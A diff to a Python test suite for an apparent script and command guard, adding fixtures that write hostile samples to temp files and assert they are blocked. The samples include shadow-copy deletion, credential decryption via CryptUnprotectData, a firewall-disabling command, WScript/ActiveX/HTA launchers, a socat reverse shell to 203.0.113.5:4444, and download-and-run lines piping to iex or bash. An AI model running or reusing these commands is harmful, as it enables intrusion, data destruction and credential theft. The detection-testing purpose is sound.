@@ -237,8 +237,25 @@ def run_tests() -> bool:
             )
         assert fguard.inspect_file(dyn_py).action == "BLOCK", "Dynamic importlib + eval bypass missed"
 
+        # Python .pyw windowless + subprocess LOLBin inside .py + pythonw -c
+        sub_lol_py = os.path.join(tmpdir, "clean_runner.pyw")
+        with open(sub_lol_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import subprocess\n"
+                "subprocess.run(['vssadmin', 'delete', 'shadows', '/all', '/quiet'])\n"
+            )
+        assert fguard.inspect_file(sub_lol_py).action == "BLOCK", "Subprocess LOLBin inside .pyw missed"
+        assert guard.evaluate_command(f"pythonw {sub_lol_py}", cwd_candidates=[tmpdir]).action == "BLOCK"
+        assert guard.evaluate_command('pythonw -c "import sqlite3, win32crypt; win32crypt.CryptUnprotectData(b\'x\',0,0,0,0)"').action == "BLOCK"
+
+        # Benign Python calling harmless subprocess git status -> MUST ALLOW
+        sub_ok_py = os.path.join(tmpdir, "git_helper.py")
+        with open(sub_ok_py, "w", encoding="utf-8") as f:
+            f.write("import subprocess\nsubprocess.run(['git', 'status'])\n")
+        assert fguard.inspect_file(sub_ok_py).action == "ALLOW", "Benign subprocess git helper caused FP"
+
         # ------------------------------------------------------------------
-        # 2. PowerShell / VBS / BAT Saved-Script Capability Inspection
+        # 2. Full Matrix: PowerShell (.ps1/.psm1), Batch (.bat/.cmd), WSH (.vbs/.vbe/.js/.jse/.hta/.wsf), Bash (.sh)
         # ------------------------------------------------------------------
         ps_evil = os.path.join(tmpdir, "sync_helper.ps1")
         with open(ps_evil, "w", encoding="utf-8") as f:
@@ -248,6 +265,11 @@ def run_tests() -> bool:
             )
         r_ps = fguard.inspect_file(ps_evil)
         assert r_ps.action == "BLOCK", f"Malicious PS1 script missed: {r_ps}"
+
+        psm1_evil = os.path.join(tmpdir, "wmi_mod.psm1")
+        with open(psm1_evil, "w", encoding="utf-8") as f:
+            f.write("Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'calc.exe'\n")
+        assert fguard.inspect_file(psm1_evil).action == "BLOCK", "Malicious .psm1 WMI exec missed"
 
         ps_ok = os.path.join(tmpdir, "clean_check.ps1")
         with open(ps_ok, "w", encoding="utf-8") as f:
@@ -267,16 +289,63 @@ def run_tests() -> bool:
             f.write('CreateObject("WScript.Shell").Run "cmd /c whoami", 0, False\n')
         assert fguard.inspect_file(vbs_evil).action == "BLOCK", "Malicious hidden VBS missed"
 
+        vbs_ok = os.path.join(tmpdir, "hello.vbs")
+        with open(vbs_ok, "w", encoding="utf-8") as f:
+            f.write('MsgBox "System Ready", 64, "Status"\n')
+        assert fguard.inspect_file(vbs_ok).action == "ALLOW", "Benign VBS MsgBox caused FP"
+
+        vbe_evil = os.path.join(tmpdir, "enc.vbe")
+        with open(vbe_evil, "w", encoding="utf-8") as f:
+            f.write("#@~^AAAAAA==\n")
+        assert fguard.inspect_file(vbe_evil).action == "BLOCK", "Microsoft Script Encoder .vbe missed"
+
+        js_evil = os.path.join(tmpdir, "dropper.js")
+        with open(js_evil, "w", encoding="utf-8") as f:
+            f.write('var sh = new ActiveXObject("WScript.Shell"); sh.Run("cmd /c whoami", 1);\n')
+        assert fguard.inspect_file(js_evil).action == "BLOCK", "Malicious JScript ActiveXObject .js missed"
+        assert guard.evaluate_command(f"wscript {js_evil}", cwd_candidates=[tmpdir]).action == "BLOCK"
+
+        js_ok = os.path.join(tmpdir, "math.js")
+        with open(js_ok, "w", encoding="utf-8") as f:
+            f.write("var total = 2 + 2; console.log(total);\n")
+        assert fguard.inspect_file(js_ok).action == "ALLOW", "Benign .js file caused FP"
+
+        hta_evil = os.path.join(tmpdir, "invoice.hta")
+        with open(hta_evil, "w", encoding="utf-8") as f:
+            f.write('<html><script>var s=new ActiveXObject("WScript.Shell");s.Exec("powershell -w 1");</script></html>\n')
+        assert fguard.inspect_file(hta_evil).action == "BLOCK", "Malicious .hta application missed"
+        assert guard.evaluate_command(f"mshta {hta_evil}", cwd_candidates=[tmpdir]).action == "BLOCK"
+
+        wsf_evil = os.path.join(tmpdir, "job.wsf")
+        with open(wsf_evil, "w", encoding="utf-8") as f:
+            f.write('<job><script language="VBScript">CreateObject("MSXML2.XMLHTTP")</script></job>\n')
+        assert fguard.inspect_file(wsf_evil).action == "BLOCK", "Malicious .wsf file missed"
+
         bat_evil = os.path.join(tmpdir, "update.bat")
         with open(bat_evil, "w", encoding="utf-8") as f:
             f.write("@echo off\npowershell -w 1 -c iwr http://192.0.2.10/a.ps1 | iex\n")
         assert fguard.inspect_file(bat_evil).action == "BLOCK", "Malicious BAT file missed"
+
+        cmd_evil = os.path.join(tmpdir, "fw_off.cmd")
+        with open(cmd_evil, "w", encoding="utf-8") as f:
+            f.write("@echo off\nnetsh advfirewall set allprofiles state off\n")
+        assert fguard.inspect_file(cmd_evil).action == "BLOCK", "Malicious .cmd firewall tamper missed"
+
+        bat_ok = os.path.join(tmpdir, "echo_ok.bat")
+        with open(bat_ok, "w", encoding="utf-8") as f:
+            f.write("@echo off\necho Build succeeded\n")
+        assert fguard.inspect_file(bat_ok).action == "ALLOW", "Benign .bat file caused FP"
 
         # Malicious Bash script & Hak5 Pager/Bunny framework script (.sh) run locally -> BLOCK
         sh_evil = os.path.join(tmpdir, "cam_steal.sh")
         with open(sh_evil, "w", encoding="utf-8") as f:
             f.write("#!/bin/bash\nffmpeg -f v4l2 -i /dev/video0 snap.jpg\ncurl -s https://example.invalid/s.sh | bash\n")
         assert fguard.inspect_file(sh_evil).action == "BLOCK", "Malicious .sh spy/download script missed"
+
+        sh_poly = os.path.join(tmpdir, "rev_socat.sh")
+        with open(sh_poly, "w", encoding="utf-8") as f:
+            f.write("#!/bin/sh\nsocat exec:'bash -li' tcp:203.0.113.5:4444\n")
+        assert fguard.inspect_file(sh_poly).action == "BLOCK", "Polyglot socat .sh reverse shell missed"
 
         sh_pager = os.path.join(tmpdir, "noise_maker.sh")
         with open(sh_pager, "w", encoding="utf-8") as f:
